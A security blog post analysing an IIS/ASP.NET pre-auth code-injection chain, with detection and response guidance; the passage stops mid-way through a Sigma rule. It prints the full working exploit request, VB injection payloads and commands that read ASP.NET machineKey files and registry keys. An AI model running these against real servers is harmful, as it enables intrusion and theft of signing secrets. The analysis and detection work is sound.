@@ -1,0 +1,681 @@
+---
+title: "NemesIIS: The Anatomy of a URL That Became Source Code"
+description: "CVE-2026-142748 is three ordinary disagreements about a string, stacked into pre-auth RCE on a default IIS install. The vulnerability class first, then the exploit chain gadget by gadget, then what you can actually detect: IIS log shapes, the compiler process tree, and why the patch is not the end of the incident."
+date: "2026-12-13"
+author: "Mohamed Habib Jaouadi"
+tags: ["vulnerability-research", "iis", "aspnet", "dotnet", "code-injection", "parser-differentials", "detection-engineering", "incident-response", "soc"]
+# banner: "/banners/posts/nemesiis-aspnet-rce.jpg"
+# bannerAlt: "A web server rack photographed from a low angle under harsh light"
+visibility: "public"
+---
+
+> **Status note:** this is a live event. CVE-2026-142748 was published on 8 December 2026 and was being exploited in bulk within hours. Everything below reflects the public record as of **13 December 2026**, including the Searchlight Cyber write-up, Microsoft's update tables, and the first week of incident response reporting. Indicator lists and patch coverage will have moved by the time you read it. The mechanics and the detection logic will not.
+
+A single unauthenticated HTTP `GET` request. No login, no user interaction, no second stage. It arrives at a default IIS install that is hosting nothing in particular, and code of the attacker's choosing runs inside `w3wp.exe` as the application pool identity. On Exchange, where the pools run as `LocalSystem`, it runs as SYSTEM.
+
+That is **NemesIIS**, CVE-2026-142748, CVSS 9.8, and the reason it deserves a full breakdown is not the impact. Plenty of things are 9.8. It deserves one because of *how it is built*. There is no memory corruption anywhere in it: no heap grooming, no ROP chain, nothing that DEP, ASLR, CFG or CET has any opinion about. Every link in the chain is the same kind of thing, two pieces of software looking at the same string and disagreeing about what it means. Stack three of those disagreements in the right order and a filename becomes a program.
+
+This post goes in three passes. First the **class** of bug this is, because the class is older and more general than the CVE and will produce more CVEs after it. Then the **vulnerability itself**, gadget by gadget, down to the bytes of the request. Then **detection**, which is where most of the operational value is, and where the obvious approach (match the exploit string) is the one that ages worst.
+
+## Part 1: The class
+
+### Injection into generated source
+
+Most injection bugs are familiar because the sink is familiar. SQL injection has a query parser at the end of it. Command injection has a shell. Template injection has an expression evaluator. The pattern is always the same: a string assembled from a trusted template plus untrusted data gets handed to something that parses it as a language, and the untrusted part escapes its intended slot and becomes structure instead of content.
+
+NemesIIS is in that family, formally **CWE-94, code injection**, but the specific sink is worth naming on its own because it is badly under-examined: **a code generator that writes untrusted data into source text it is about to compile**.
+
+This sink exists in far more systems than people expect, and it exists in a particularly overlooked corner of them. Any framework that compiles something at runtime (a template, a page, a query, an ORM expression, a serializer, a generated client) is building source text in memory and handing it to a compiler. That generated source almost always carries **debug metadata** so the resulting stack traces are useful: a `#line` directive in C, a `#ExternalSource` directive in Visual Basic, a `sourceMappingURL` comment in JavaScript, a `file` and `line` pair on a Python AST node.
+
+Debug metadata is where NemesIIS lives, and that is the general lesson worth taking. Metadata channels get written by one-line helper functions that nobody treats as a security boundary, because the data they carry is "just a filename." A filename feels like infrastructure rather than input. This entire bug class is the gap between those two feelings:
+
+| Sink | Trusted-looking datum that is actually input | Classic failure |
+|---|---|---|
+| SQL parser | Column or table name | Identifier injection past a parameterised query |
+| Shell | Argument that begins with `-` | Argument injection (`--output=...`, `-o ProxyCommand=...`) |
+| Code generator | Source file name, line number | **This CVE** |
+| Archive extractor | Entry path inside the archive | Zip Slip |
+| Log pipeline | Log message body | Log4Shell-style lookup evaluation |
+| Linker or build system | Object file path | Build-time command execution |
+
+Each row is the same mistake. A value arrived through a channel the developer mentally classified as "ours," so the escaping that was carefully applied to the channel marked "theirs" was never applied to it.
+
+### Parser differentials
+
+The second class is the one that *delivers* attacker bytes to that sink, and it is the more interesting of the two.
+
+A parser differential exists whenever two or more components must agree on the meaning of the same input and do not. Nothing has to be buggy in the ordinary sense. Each parser can be individually correct and internally consistent. The vulnerability lives in the gap between them, which means it belongs to no single component and shows up in no single component's test suite.
+
+This is the core observation of [language-theoretic security](/posts/language-theory-in-security): input handling is parsing, parsing is the recognition of a language, and when two recognisers for nominally the same language accept different strings, the difference *is* the attack surface. HTTP request smuggling is a differential between a front end and a back end over where a request ends. Unicode normalisation bugs are differentials between a validator and a consumer over what two strings are. And web path confusion, the species here, is a differential over the single question every web stack has to answer dozens of times per request: **where does the path end and the rest begin?**
+
+An IIS request carries that question through at least five parsers in sequence: `HTTP.sys` in the kernel, the IIS native pipeline, the ASP.NET ISAPI filter, the managed `System.Web` request objects, and finally `System.IO` path handling on the way to the filesystem. Each maintains its own view of the same URL. ASP.NET even exposes several of them as separate properties on one object:
+
+```text
+GET /app/page.aspx/extra?x=1
+
+Request.FilePath     = /app/page.aspx
+Request.PathInfo     = /extra
+Request.Path         = /app/page.aspx/extra
+Request.PhysicalPath = C:\inetpub\wwwroot\app\page.aspx
+```
+
+Those values have to stay consistent with each other, with what the kernel decided, and with what the filesystem will do. Keeping them consistent is a whole-stack invariant that no single layer owns. NemesIIS breaks it twice.
+
+### Why the combination is so dangerous
+
+Separately, these two classes are limited. A path confusion bug gets you *a file you should not have reached*, which on a hardened server is often nothing useful. A codegen injection bug needs you to already control a filename, which you normally do not.
+
+Composed, they cover for each other precisely:
+
+1. **Path traversal** reaches a Visual Basic page that Windows itself ships, outside the web root, so the attacker never has to upload anything.
+2. **Path and query confusion** smuggles characters past the input validator that would otherwise reject them, and sidesteps the URL length limit that makes the traversal too short to be useful.
+3. **Codegen injection** turns the whole reached path, attacker-controlled prefix and all, into Visual Basic statements in the generated source of that page.
+
+There is one more property of this class that matters strategically. Because nothing here corrupts memory, **none of the last twenty years of exploit mitigation applies**. There is no payload to mark non-executable, no address to randomise, no control-flow edge to validate. The exploit is a string, the compiler is doing exactly its job, and the "shellcode" is the Visual Basic source the compiler was given. Logic bugs of this shape are reliable on the first attempt, across every patch level and every CPU, which is why mass exploitation started within hours rather than weeks. It is also why the [EPSS score moved from 9.18% to 99.06% in a single day](/posts/cvss-patch-prioritization-epss-kev): the thing EPSS estimates, "will this actually get used," has a very different answer for a deterministic logic bug than for a memory-corruption bug carrying the same CVSS.
+
+## Part 2: The vulnerability
+
+### Scope first
+
+Before the mechanics, the boundary, because this gets confused constantly.
+
+- **Affected:** classic ASP.NET on **.NET Framework** (branches 3.5, 4.6.2, 4.7, 4.7.1, 4.7.2, 4.8, 4.8.1), served by IIS, on Windows Server 2012 through Windows Server 2025. The vulnerable managed code is in **`System.Web.dll`**, with supporting roles for the native `aspnet_filter.dll` and `iisutil.dll`.
+- **Not affected:** **ASP.NET Core and .NET 5 or later**, even behind IIS. Different compilation pipeline, different code generator, different path handling.
+
+The preconditions are all defaults: network access to the web port, ASP.NET 4 enabled in IIS, legacy path handling (on by default for any application that does not target .NET Framework 4.6.2 or later), runtime compilation (the default), and a Visual Basic page on disk, which Windows supplies for free. Searchlight demonstrated it against a **fresh Windows install with IIS and ASP.NET enabled and the default website untouched**. There is no application to be insecure. The platform is the vulnerability.
+
+Discovery credit goes to Adam Kues at Searchlight Cyber, with research assisted by OpenAI's Daybreak models, reported jointly by Searchlight and OpenAI to Microsoft on 2 December 2026.
+
+### Gadget A: three dots are two dots
+
+ASP.NET keeps an `AppContext` switch called `Switch.System.IO.UseLegacyPathHandling`. It is defaulted to `true` by `AppContextDefaultValues` whenever the application's *targeted* HTTP runtime version is 40601 or lower, meaning any site whose `<httpRuntime targetFramework>` is below 4.6.2 or absent entirely. Note *targeted*, not installed: a site can compile against 4.8 and still be in legacy mode because its `<httpRuntime>` element says 4.5 or says nothing at all. Most real applications are in legacy mode, and so is the default website.
+
+With that switch on, path normalisation runs through `System.IO.Path.LegacyNormalizePath`, which has a quirk. For a run of dots where the count is two or more, the count is clamped to 2. So `...`, `....` and `.....` all normalise to `..`:
+
+```text
+On disk, with legacy path handling:
+  \aaa\bbb\...\ccc\.....\ddd   resolves to   \aaa\ddd
+```
+
+Nothing above `System.IO` agrees. `HTTP.sys`, IIS and ASP.NET's own URL layer all treat `...` as an ordinary, perfectly legal filename, because it is one. That is the differential: one component in the stack collapses a segment that four others pass through untouched.
+
+ASP.NET does have a guard for exactly this, `System.Web.Util.FileUtil.IsSuspiciousPhysicalPath`, and under normal conditions the guard is sound. It canonicalises the path with `Path.GetFullPath` and rejects any mismatch, which catches every traversal encoding you can think of.
+
+The problem is the fallback. When the path is longer than 259 characters, or contains a colon past position 2, the function abandons `GetFullPath` and uses a hand-rolled check instead. The hand-rolled check searches for the literal string `"\.."` and nothing else. It has no idea `...` is interesting:
+
+```text
+IsSuspiciousPhysicalPath(path)
+
+  length <= 259  and  no stray colon
+      -> compare path against Path.GetFullPath(path), reject on mismatch   [sound]
+
+  length  > 259  or  path.IndexOf(':', 2) > 0
+      -> scan for the literal "\.." only                                   [blind to "\...\"]
+```
+
+So the traversal primitive is: **make the path longer than 259 characters, then put the `\...\` segments after the padding.** The function recurses on prefixes, so the padding has to come first, otherwise a shorter prefix drops back under the limit and gets the sound check.
+
+On its own this is nearly useless. The default `maxUrlLength` is 260, the check runs on web root plus path, and `C:\inetpub\wwwroot` already consumes 18 characters, leaving roughly 18 characters for all of the traversal and the target filename. Searchlight's own word for it is "extremely limiting." Arbitrary file *read* is not available either, because native IIS file handling never interprets the traversal. And the colon branch is unreachable by itself, because stock IIS and ASP.NET reject a colon in a path.
+
+Which is what the second gadget is for.
+
+### Gadget B: a pointer that forgot to move
+
+Cookieless sessions are an ancient ASP.NET feature that carries the session identifier in the URL path: `GET /(S(abc123))/foo/bar.aspx`. Token processing is enabled by default, and `aspnet_filter.dll` is loaded by IIS whenever ASP.NET 4 is installed. **Your application does not have to use cookieless sessions for any of this to be active.** The filter strips the token before IIS routes the request, and stripping it kicks off a re-normalisation of the remaining URL inside a native state machine in `iisutil.dll`.
+
+That state machine walks the URL resolving `.` and `..`, copying bytes from `src` to `dst`, and remembering where the query string began. Reverse engineered, the relevant transitions are:
+
+```c
+// On reaching '?' while still in the path:
+if (part == ABS_PATH && *src == '?') {
+    part = QUERY_STRING;
+    savedQuery = dst;            // remember where the query starts
+}
+
+// On resolving a "/.." backup:
+if (action == ACTION_BACKUP) {
+    dst--;                       // dst rewinds...
+    /* then walk dst back to the previous '/' */
+}                                // ...but savedQuery does not
+
+// At the end:
+*bytesCopied = (dst - out) * sizeof(WCHAR);
+*queryOut    = savedQuery;       // split taken at a possibly stale index
+```
+
+`savedQuery` is an index into the output buffer. `dst` can move backwards. `savedQuery` never does. Walk `/a/..?q=1` through it:
+
+1. `/a/` is emitted, two dots are pending.
+2. `?` is reached, so `savedQuery` is set to 3.
+3. The pending backup rewinds `dst` to 1. The buffer is now `/`.
+4. The query text is written, giving a final buffer of `/?q=1`.
+5. The path and query split is taken at index 3, which is now wrong by two.
+
+The normalisation itself is correct. The *split* is taken at a stale offset, so IIS reports path `/?q` and query `=1`. Part of the query string has become part of the path, after `HTTP.sys` finished validating it as a query string.
+
+That is a general-purpose smuggling primitive, and two things get smuggled with it.
+
+**Backslashes.** The request `GET /(X(A))/p/ssssss/..?\..\..?q=1` resolves to path `/p/?\..\..` with query `q=1`. A backslash traversal now sits inside the path, and `HTTP.sys` never objected because in the original request that text was query string. Native IIS still will not traverse, since it prefixes every path with `\\?\`, which disables traversal interpretation. ASP.NET does not.
+
+**Colons.** `HttpRequest.ValidateInputIfRequiredByConfig()` is the character validator, and it checks the wrong one of those five path views:
+
+```csharp
+string path = this.Path;                          // the NORMALIZED path
+if (path.IndexOfAny(invalidCharacters) >= 0)
+    throw new HttpException(400, "Invalid request path");
+```
+
+Given pipeline path `/x:y/probe.ashx/?\..\..\..`, ASP.NET builds `Request.Path` by converting backslashes to forward slashes and resolving parents, which collapses the whole thing to `/`. The validator sees `/`, finds no colon, and passes. But `Request.FilePath` is built separately from the script-name portion and still reads `/x:y/probe.ashx`. The colon is now in the physical path.
+
+That single move pays twice. It unlocks the colon branch of `IsSuspiciousPhysicalPath`, so the long-path fallback no longer needs 260 characters of padding, **and** it defeats the `maxUrlLength` limit entirely, because the limit is measured against `Request.Path`, which is now one character long. Gadget A's crippling length budget disappears.
+
+A quieter variant of the same gadget gives **source disclosure** with no compiler involved at all. With a handler mapping `*.js` to `System.Web.StaticFileHandler`, a crafted request leaves the physical path pointing at `C:\inetpub\wwwroot\Default.aspx.js\?\..` while the selected handler is still the static file handler. ASP.NET then trims path info from the physical path using a length computed from the *virtual* path:
+
+```csharp
+int pathInfoLength = path.Length - filePath.Length;
+if (pathInfoLength > 0) {
+    pathInfo = path.Substring(filePath.Length);
+    int remaining = pathTranslated.Length - pathInfoLength;
+    if (remaining > 0) pathTranslated = pathTranslated.Substring(0, remaining);
+}
+```
+
+The assumption that the virtual and physical paths differ by the same number of characters does not survive gadget B. It chops eight characters, rewrites the physical path to `C:\inetpub\wwwroot\Default.aspx`, and serves the page's source as a static file.
+
+### Gadget C: the filename becomes a statement
+
+Now the sink. When ASP.NET compiles a page at runtime it emits the page's source file name into the generated code as a Visual Basic compiler directive, so that exceptions report useful locations:
+
+```vbnet
+#ExternalSource("C:\inetpub\wwwroot\Default.aspx",4)
+    __w.Write("...")
+#End ExternalSource
+```
+
+The emitter is four lines of `Microsoft.VisualBasic.VBCodeGenerator`:
+
+```csharp
+protected override void GenerateLinePragmaStart(CodeLinePragma e) {
+    Output.WriteLine("");
+    Output.Write("#ExternalSource(\"");
+    Output.Write(e.FileName);          // <-- no escaping, ever
+    Output.Write("\",");
+    Output.Write(e.LineNumber);
+    Output.WriteLine(")");
+}
+```
+
+`e.FileName` is written raw, and crucially it is the **pre-normalisation** path, so it still contains the attacker's padding and `...` segments. Gadget A aliases a file, so `/Default.aspx` and `/BBBB...BBBB/.../Default.aspx` are the same file on disk, but only the second one gets reflected verbatim into the directive.
+
+ASP.NET's accidental protection is that Windows filenames cannot contain an ASCII double quote, and ASP.NET rejects filenames ending in a backslash. You cannot close the string with `"`.
+
+Visual Basic, however, accepts characters that Windows filenames permit:
+
+| Character | Code point | Percent-encoded | Role in the payload |
+|---|---|---|---|
+| `”` right double quotation mark | U+201D | `%E2%80%9D` | Closes the directive's string |
+| `“` left double quotation mark | U+201C | `%E2%80%9C` | Opens string literals in the payload |
+| `＂` fullwidth quotation mark | U+FF02 | `%EF%BC%82` | Interchangeable alternative |
+| line separator | U+2028 | `%E2%80%A8` | Statement break, since `\n` is illegal in a filename |
+| `#` | U+0023 | `%23` | Begins `#If`, `#Const`, `#ExternalSource` |
+
+VB's lexer treats the curly and fullwidth quotes as string delimiters and U+2028 as a line terminator. NTFS treats all of them as unremarkable filename characters. That mismatch, one lexer and one filesystem disagreeing about which characters are special, is the entire breakout. It is the same class as gadget B, one layer up.
+
+The proof of concept is a filename that closes the directive, ends the external source block, writes some output, and re-opens a directive so the second emission of the filename does not break the file:
+
+```vbnet
+A”,1)
+#End ExternalSource
+Response.Write(“INJECTED-”)
+Response.Write(43-1)
+#ExternalSource(“BBBBBBBB
+```
+
+The response body begins `INJECTED-42`, so `43-1` was evaluated server side.
+
+### The carrier page
+
+The chain needs a Visual Basic `.aspx` file that exists on every Windows install, since the attacker cannot upload one. Two facts combine to supply it. First, an `.aspx` page with no `<%@ Page Language="C#" %>` declaration compiles as **Visual Basic by default**. Second, Windows ships the old ASP.NET Web Site Administration Tool in the component store:
+
+```text
+C:\Windows\WinSxS\x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b\default.aspx
+```
+
+Those directory names have changed only a handful of times across years of Windows builds, so the enumeration space is tiny: public tooling brute-forces a list of about 46 of them. The stable middle token `aspnet_webadmin_b03f5f7f11d50a3a` is the part worth remembering, because it is also the best single detection string in the whole chain.
+
+The joke is that these files were never meant to be executed at all. They are DCS-format compressed blobs beginning with the bytes `DCS\x01`. With no language declaration, ASP.NET assumes Visual Basic, and to the compiler a binary blob is just a very long literal string that gets emitted as HTML. Completely harmless, which is exactly why nobody ever hardened it.
+
+### The last hurdle, and the constructor trick
+
+One problem remains. The `\..\` sequences needed for the colon trick make `System.Web.Util.UrlPath.ReduceVirtualPath` throw:
+
+```text
+System.Web.HttpException: Cannot use a leading .. to exit above the top directory.
+   at System.Web.Util.UrlPath.ReduceVirtualPath(String path)
+   at System.Web.VirtualPath.Create(String virtualPath, VirtualPathOptions options)
+   at System.Web.HttpRequest.get_PathInfoObject()
+   at System.Web.HttpRequest.get_PathInfo()
+   at System.Web.Script.Services.RestHandlerFactory.IsRestMethodCall(HttpRequest request)
+   at System.Web.Handlers.ScriptModule.OnPostAcquireRequestState(Object sender, EventArgs e)
+```
+
+An exception, and the request fails. Except the exception is thrown *after* the page has already been compiled and instantiated, inside `PageHandlerFactory.GetHandlerHelper`:
+
+```text
+PageHandlerFactory.GetHandlerHelper
+  -> BuildManager.CreateInstanceFromVirtualPath(virtualPath, typeof(Page), context, true)
+     -> BuildManager.GetVirtualPathObjectFactory(...)
+        -> factory.CreateInstance()        // New ASP.<page type>()
+```
+
+Anything that runs as a side effect of `New` runs before the exception propagates, and in .NET the thing that runs on first touch of a type is the **type initializer**: Visual Basic's `Shared Sub New`, compiled to `.cctor`. So the payload closes out the surrounding method, opens a `Shared Sub New`, does its work, and uses VB conditional compilation (`#If P=0`, `#Const P=1`, `#EndIf`) to neutralise the later re-emissions of the filename:
+
+```vbnet
+:”,1)
+#If P=0
+End Sub
+Shared Sub New
+Dim r=HttpContext.Current.Response
+r.Headers(“X-Marker”)=“hackedhacked”
+r.End
+End Sub
+Sub R(__ctrl)
+#Const P=1
+#EndIf
+'
+```
+
+This detail is also the single most important fact for detection, so it is worth stating plainly now and again later: **the injected code runs to completion before ASP.NET decides the request was invalid.** A request that executed a command can finish as HTTP 500. Response codes tell you nothing about whether the attack worked.
+
+### The complete request
+
+Assembled, the published one-shot proof of concept is a single `GET`:
+
+```http
+GET /(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Headers(%E2%80%9CX-Marker%E2%80%9D)=%E2%80%9Chackedhacked%E2%80%9D%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x HTTP/1.1
+Host: target
+Connection: close
+```
+
+```http
+HTTP/1.1 200 OK
+Server: Microsoft-IIS/10.0
+X-Marker: hackedhacked
+X-AspNet-Version: 4.0.30319
+X-Powered-By: ASP.NET
+Content-Length: 0
+```
+
+Read left to right, every segment is one of the three gadgets:
+
+| Segment | Gadget | Purpose |
+|---|---|---|
+| `/(X(A))/` | B | Cookieless session token, triggering the `aspnet_filter.dll` strip and the `iisutil.dll` rewrite |
+| `:` | B | Smuggled colon, unlocking the long-path fallback and defeating `maxUrlLength` |
+| `%E2%80%9D,1)` | C | Closes `#ExternalSource("...` and its line number |
+| `%E2%80%A8`-separated VB | C | The payload, one statement per line separator |
+| `'` | C | Comments out whatever follows on that line |
+| `/.../` eight times | A | Legacy multi-dot traversal out of the web root |
+| `/Windows/WinSxS/...aspnet_webadmin.../default.aspx` | A | The Visual Basic carrier page |
+| `/sssss.../..?\..\..\...?x` | B | Padding plus the stale-pointer tail that makes the whole thing parse |
+
+Traversal depth is the only parameter that needs tuning, and it is just the folder depth of the site: 2 for the default IIS site, 4 for WSUS.
+
+### What happened next
+
+The timeline is the part worth internalising if you set patch windows for a living.
+
+| Date (UTC) | Event |
+|---|---|
+| 2 Dec 2026 | Searchlight Cyber and OpenAI disclose privately to Microsoft |
+| 8 Dec 2026 | Microsoft publishes CVE-2026-142748 and the .NET Framework updates; Searchlight announces without details |
+| 8 Dec, 21:09 | First public proof-of-concept repositories appear on GitHub |
+| 8 Dec, 23:22 | First probes recorded in the wild, roughly two hours after the first PoC |
+| 9 Dec, ~07:00 | Mass exploitation begins, growing past 160 source addresses |
+| 9 Dec | Searchlight publishes the full write-up; IR teams report command execution, machine key theft, Cobalt Strike, cryptominers |
+| 9 Dec | CISA adds the CVE to KEV with a three-day remediation deadline of 12 December |
+| 10 Dec | Microsoft marks it exploited; over 2,300 source addresses; ransomware attempts reported |
+| 12 Dec | Unit 42 confirms Sorry ransomware deployed to a vulnerable Exchange server |
+
+Reported volume for the first 30 hours is over 625,000 exploit attempts, from roughly 400 new source addresses per hour at peak. That pattern, many independent sources arriving in parallel rather than a spreading front, is consistent with many separate actors and **not** with a worm. Huntress counted 2,261 affected hosts by 02:30 on 10 December. For exposure scale, Cortex Xpanse measured over 1.2 million internet-exposed ASP.NET instances on an affected .NET Framework line across roughly 869,000 addresses, more than 90% of them IIS.
+
+Post-exploitation has been broad rather than targeted, which fits opportunistic mass exploitation:
+
+- **Reconnaissance** under `w3wp.exe`: `whoami`, `hostname`, `ipconfig`, `tasklist`, `netstat -ano`, `net user`, `route print`, `systeminfo`, internal subnet sweeps.
+- **Machine key theft**, the single most consequential action, covered below.
+- **Privilege escalation** with GodPotato dropped as `C:\Windows\Temp\gp.exe`, fetched with `certutil.exe`. The default app pool holds impersonation privilege, so app pool to SYSTEM is routine.
+- **Web shells** as small `.aspx`, `.ashx` and `.asmx` files in subfolders of web roots, specifically to survive patching.
+- **In-memory .NET loaders**, at least five distinct variants using `Reflection.Assembly.Load` or `LoadFile` on assembly bytes carried in the exploit request itself, with no file ever touching disk.
+- **Commodity payloads**: XMRig, NukeRAT, FinalNimAgent, TDGate, Cobalt Strike 4.4.
+- **Ransomware**: Sorry ransomware on an Exchange server, loaded entirely in memory via `MSBuild.exe` running an inline C# task, encrypting to `.sorry` after stopping SQL Server and MySQL services. Mallox was attempted elsewhere and blocked.
+- **A Python backdoor on 100 or more hosts** that reads its C2 address from an Ethereum smart contract, with persistence named to imitate Microsoft Edge update components.
+
+Two details from that list change how you should think about response. First, several chains never write an executable: the exploit request carries a .NET assembly, the loader reflects it into memory, and the ransomware itself exists only inside `w3wp.exe` and `MSBuild.exe`, both Microsoft-signed. On Exchange, every stage of that runs as SYSTEM inside signed processes. Second, when `certutil` downloads were blocked at one victim, the actors rebuilt the payload on the server from Base64 chunks sent through the exploit's own command channel using `echo|set /p=`. The exploit is not just initial access, it is a general-purpose command channel for as long as the host stays unpatched.
+
+### The patch, and the thing the patch does not fix
+
+Microsoft's fix is a .NET Framework update, and this is where a lot of organisations have gone wrong in the last week.
+
+- The .NET Framework update is a **separate package from the monthly Windows cumulative update** on most versions. A server showing December's Windows update installed can still be entirely vulnerable.
+- **A restart is mandatory.** Until the host restarts, worker processes keep running the old code. A patch management tool reporting the KB as installed with a reboot pending is reporting a vulnerable server.
+- The authoritative check is not the KB list, it is the file version of `System.Web.dll`. Fixed builds are **4.7.4152.0**, **4.8.4813.0**, **4.8.9366.0** and **4.8.10011.0**.
+- **Windows Server 2012 and 2012 R2 have no update and none is expected.** Their Extended Security Update programme ended on 14 October 2026, and command execution has been observed on servers back to 2012 R2 in the wild. Those hosts need to come off the internet. Unofficial micropatches exist, but they are not a long-term answer.
+
+```powershell
+# The only authoritative patch check on a given host
+(Get-Item "$env:windir\Microsoft.NET\Framework64\v4.0.30319\System.Web.dll").VersionInfo.FileVersion
+(Get-CimInstance Win32_OperatingSystem).LastBootUpTime   # must be AFTER the update
+
+# Is ASP.NET on .NET Framework even present
+Get-WindowsFeature Web-Server, Web-Asp-Net, Web-Asp-Net45 | Select-Object Name, InstallState
+```
+
+Then the part that is easy to miss entirely. Patching this CVE does not end an intrusion, because of what the attackers took first:
+
+```text
+findstr /s /i /c:machineKey C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Config\*.config
+reg query HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0\AutoGenKeys /s
+```
+
+The ASP.NET `machineKey` signs and encrypts `__VIEWSTATE`. An attacker holding it can forge a signed ViewState payload that ASP.NET will deserialise into code execution, on a **fully patched** server, with no exploit involved at all. That is a durable, patch-immune backdoor obtained in the first ten seconds of the intrusion, and it was one of the very first things mass exploitation went after. On RD Web Access servers, one wave used an in-memory module that stole the key, including the auto-generated one, without writing anything to disk.
+
+The ordering matters: **patch, restart, then rotate keys.** Rotate before the restart and the new key gets stolen the same way the old one was. Rotation signs users out and invalidates ViewState and authentication tickets, in a web farm the same value has to be applied on every node, and SharePoint and Exchange manage their own keys and need Microsoft's product-specific procedures rather than hand-edited `web.config` files.
+
+## Part 3: Detection
+
+Detection for something like this falls into three tiers, and they decay at very different rates. Build all three, but know which is which.
+
+### Tier 1: request shape, in the IIS logs
+
+This is the highest-volume and lowest-effort tier, and the one that will stop working first, because it matches the published exploit rather than the vulnerability. CERT-EU has already warned that variants will get past rules built on the known request shape. Use it for triage and for answering "were we hit," not as a durable control.
+
+The decoded path lands in **`cs-uri-stem`**, not the query string, so the injected Visual Basic is usually sitting in the log in readable form, with spaces logged as `+`. Markers, in rough order of confidence:
+
+| Marker | Why it is strong |
+|---|---|
+| `aspnet_webadmin` anywhere in a request path | Nothing legitimate ever requests the WinSxS Web Site Administration Tool |
+| A run of 7 or 8 `/.../` segments followed by `Windows/WinSxS/.../default.aspx` | The full traversal signature |
+| Path beginning `/:”,1)` | Every variant of the public exploit opens this way: colon, U+201D, `,1)` |
+| `Shared+Sub+New`, `HttpContext.Current.Response`, `Sub+R(__ctrl)`, `#Const+P=1` | The payload itself, legible in the log |
+| `GET` for `o_` plus six characters plus `.txt` | The attacker reading command output back, which means a command ran |
+| A literal `?` inside the path, or 250 to 298 padding characters | The gadget B tail and the gadget A padding |
+| Cookieless token `/(X(...))/` on a site that does not use cookieless sessions | Weak alone, strong in combination |
+
+Encoded forms to hunt for, since attackers vary them: `%E2%80%9C`, `%E2%80%9D` and `%EF%BC%82` for the quotes, `%E2%80%A8` and `%E2%80%A9` for the separators, and the raw decoded characters as well. CERT-FR's compact regex, reported to produce no false positives against the public exploit code, is just the co-occurrence of a quote and a separator:
+
+```regex
+(%E2%80%9[CD]|%EF%BC%82).*%E2%80%A[89]
+```
+
+Three operational cautions here, each of which has already produced wrong conclusions in the field.
+
+1. **The status code means nothing.** The payload runs in a static constructor before ASP.NET raises its path error, so a successful compromise commonly logs HTTP 500. Many sites return 200 for every URL, so 200 proves nothing either, and a 404 does not prove you are patched. It usually just means the attacker guessed the wrong WinSxS folder name and will try the next one.
+2. **Check every site and binding, port 80 included.** Exploit traffic has arrived over plain HTTP throughout.
+3. **Also read `C:\Windows\System32\LogFiles\HTTPERR`.** Length-padding probes that `HTTP.sys` rejected show up there and nowhere else.
+
+A Sentinel hunt that scores markers rather than matching any single one, which is the right shape for a signature this noisy (adapted from ThreatDefence's published hunt):
+
+<CollapsibleCode title="KQL: score NemesIIS markers in W3CIISLog" language="kql">
+
+```kql
+let lineSep = make_string(8232);   // U+2028
+let paraSep = make_string(8233);   // U+2029
+W3CIISLog
+| where TimeGenerated > datetime(2026-12-08)
+| extend Uri = strcat(csUriStem, "?", csUriQuery)
+| extend UriLower = tolower(Uri)
+| extend Checks = pack_array(
+    iff(UriLower contains "aspnet_webadmin" or UriLower contains "winsxs", "winsxs-page", ""),
+    iff(Uri contains "“" or Uri contains "”" or Uri contains "＂"
+        or UriLower contains "%e2%80%9c" or UriLower contains "%e2%80%9d"
+        or UriLower contains "%ef%bc%82", "unicode-quote", ""),
+    iff(Uri contains lineSep or Uri contains paraSep
+        or UriLower contains "%e2%80%a8" or UriLower contains "%e2%80%a9", "line-separator", ""),
+    iff(Uri contains "/.../" or Uri contains @"\..\", "dot-traversal", ""),
+    iff(UriLower contains "shared+sub+new" or UriLower contains "shared sub new"
+        or UriLower contains "__ctrl" or UriLower contains "httpcontext"
+        or UriLower contains "wscript.shell", "vb-code", ""),
+    iff(UriLower matches regex @"o_[a-z0-9]{6}\.txt", "output-readback", ""),
+    iff(Uri matches regex @"/\([A-Za-z]\([^)]*\)\)/", "cookieless-token", ""),
+    iff(strlen(csUriStem) > 259, "long-path", ""))
+| mv-apply m = Checks to typeof(string) on (where isnotempty(m) | summarize Markers=make_set(m))
+| where array_length(Markers) >= 2
+| project TimeGenerated, Computer, sSiteName, cIP, csMethod, scStatus, csUserAgent, Markers, csUriStem
+| order by TimeGenerated asc
+```
+
+</CollapsibleCode>
+
+Any `output-readback` hit deserves review on its own, even without a second marker, because it implies a command already ran and the attacker came back for the output.
+
+### Tier 2: the compiler under the web server
+
+This is the tier worth building properly, because it matches the **mechanism** rather than the payload. Any future variant of this bug class, any new encoding, any different carrier page, still has to end with the ASP.NET runtime compiler running on behalf of an unauthenticated request and then something executing. That is a structural invariant of the vulnerability, not a string in it.
+
+The canonical chain is `w3wp.exe` to `vbc.exe` (twice per compile) to `cmd.exe` or `powershell.exe` to discovery tooling.
+
+Three observations make this cheap to operationalise:
+
+- **`vbc.exe` under `w3wp.exe` is close to free signal on a C# estate.** If your applications are written in C#, the Visual Basic compiler has no business running under your web server at all.
+- **A rejected request produces no compile.** The compile step only happens when the chain worked far enough to reach `BuildManager`, so the compiler is a much better success indicator than the HTTP status code.
+- **`whoami.exe` or `HOSTNAME.EXE` started directly by `w3wp.exe`, with no `cmd.exe` in between**, means injected code ran inside the worker itself.
+
+Two rules, written from the mechanics rather than copied from a vendor, so treat them as a starting point and tune them in your own environment:
+
+```yaml
+title: ASP.NET Runtime Compiler Invoked by IIS Worker Process
+id: 7c1f1b90-3f2a-4a51-9c3b-2f5a6d8e4a11
+status: experimental
+description: >
+  The ASP.NET runtime compiler running as a child of the IIS worker process.
+  Expected after a deployment or an app pool recycle, and otherwise a strong
+  indicator that an unauthenticated request reached the dynamic compilation
+  pipeline (CVE-2026-142748, NemesIIS).
+logsource:
